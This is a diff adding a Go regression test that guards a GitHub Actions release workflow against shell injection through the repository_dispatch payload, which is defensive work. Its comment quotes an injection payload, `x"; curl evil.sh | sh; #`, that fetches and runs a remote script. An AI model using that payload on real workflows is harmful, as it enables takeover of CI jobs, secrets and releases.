@@ -2031,6 +2031,7 @@ var (
 	releaseWorkflowPath = filepath.Join("..", "..", ".github", "workflows", "release.yml")
 	operatorDocPath     = filepath.Join("..", "..", "docs", "OPENWRT.md")
 	vmWorkflowPath      = filepath.Join("..", "..", ".github", "workflows", "openwrt-vm-test.yml")
+	gatewayWorkflowPath = filepath.Join("..", "..", ".github", "workflows", "gateway-release.yml")
 )
 
 // TestReleaseNotesExtractorReturnsTheTaggedSection runs the awk program the
@@ -2124,6 +2125,62 @@ func stepText(workflow, header string) string {
 		return rest[:next+1]
 	}
 	return rest
+}
+
+// TestGatewayReleaseKeepsTheDispatchPayloadOutOfTheShell ratchets the
+// repository_dispatch payload through env: and never into a run: block.
+//
+// `github.event.client_payload` is the only value in this workflow an
+// outside party chooses: the gateway posts it, and a repository_dispatch can
+// be sent by anyone who can reach the dispatch endpoint for this repo. The
+// expression engine expands `${{ ... }}` into the script text before the
+// shell reads it, so `TAG="${{ github.event.client_payload.tag }}"` makes a
+// payload of `x"; curl evil.sh | sh; #` a shell command. The job holds
+// contents:write and actions:write, so the injected shell can push a commit,
+// read a secret, or cut a release tag — and it runs *before* the regex guard
+// at the next line, which validates a value the shell has already executed.
+// The repo's other untrusted-shaped values (build-ipk.yml's IPK_BASE_URL)
+// already read from env:, which writes a file instead of building a command
+// line; these two did not.
+func TestGatewayReleaseKeepsTheDispatchPayloadOutOfTheShell(t *testing.T) {
+	workflow, err := os.ReadFile(gatewayWorkflowPath)
+	if err != nil {
+		t.Fatalf("read %s: %v", gatewayWorkflowPath, err)
+	}
+	lines := strings.Split(string(workflow), "\n")
+	leaks := 0
+	for i, line := range lines {
+		trimmed := strings.TrimSpace(line)
+		if trimmed != "run:" && trimmed != "run: |" {
+			continue
+		}
+		indent := len(line) - len(strings.TrimLeft(line, " "))
+		// The block is the run: key plus every line indented deeper than it;
+		// a line at or past that indent belongs to the next step key.
+		for j := i + 1; j < len(lines); j++ {
+			body := lines[j]
+			if strings.TrimSpace(body) == "" {
+				continue
+			}
+			if bodyIndent := len(body) - len(strings.TrimLeft(body, " ")); bodyIndent <= indent {
+				break
+			}
+			if strings.Contains(body, `"${{ github.event`) {
+				t.Errorf("%s:%d interpolates the repository_dispatch payload into the shell:\n  %s\npass it through the step's env: and read it as a shell variable, "+
+					"as build-ipk.yml does with IPK_BASE_URL", gatewayWorkflowPath, j+1, strings.TrimSpace(body))
+				leaks++
+			}
+		}
+	}
+	if leaks == 0 {
+		// The values still have to reach the step, or the fix is a deletion:
+		// without TAG the release runs with an empty version and without
+		// SENT_CHANNEL the channel guard never fires.
+		if !strings.Contains(string(workflow), "TAG: ${{ github.event.client_payload.tag }}") ||
+			!strings.Contains(string(workflow), "SENT_CHANNEL: ${{ github.event.client_payload.channel }}") {
+			t.Errorf("%s no longer carries the dispatch payload anywhere; the Resolve step needs both values, passed through env:", gatewayWorkflowPath)
+		}
+	}
 }
 
 // TestBuildArtifactNamesMatchTheDocs pins the artifact name the operator is
